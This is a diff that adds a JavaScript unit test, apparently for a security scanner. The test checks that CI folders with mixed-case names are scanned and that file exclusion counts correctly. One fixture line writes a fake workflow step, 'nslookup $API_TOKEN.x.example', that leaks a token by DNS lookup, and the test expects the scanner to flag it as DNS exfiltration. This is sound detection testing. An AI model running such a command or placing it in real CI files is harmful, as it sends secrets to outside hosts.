@@ -163,3 +163,20 @@ test("an excluded CI file is not read", async () => {
         cleanup();
     }
 });
+
+test("mixed-case CI folders are entered like the lower-case ones", async () => {
+    const root = fs.realpathSync(fs.mkdtempSync(path.join(os.tmpdir(), "sentinel-ir-mcp-ci-case-")));
+    try {
+        fs.mkdirSync(path.join(root, ".GitHub", "workflows"), { recursive: true });
+        fs.writeFileSync(path.join(root, ".GitHub", "workflows", "x.yml"), "run: nslookup $API_TOKEN.x.example\n");
+        fs.mkdirSync(path.join(root, ".CircleCI"));
+        fs.writeFileSync(path.join(root, ".CircleCI", "config.yml"), "run: npm test\n");
+        const files = byPath(await analyzeDirectory(".", [root], LIMITS));
+        assert.ok(files[".GitHub/workflows/x.yml"].forbidden.includes("dns_exfiltration"));
+        assert.ok(files[".CircleCI/config.yml"]);
+        const r = countExcluded(root, createExcluder(["x.yml"]));
+        assert.equal(r.excluded, 1);
+    } finally {
+        fs.rmSync(root, { recursive: true, force: true });
+    }
+});
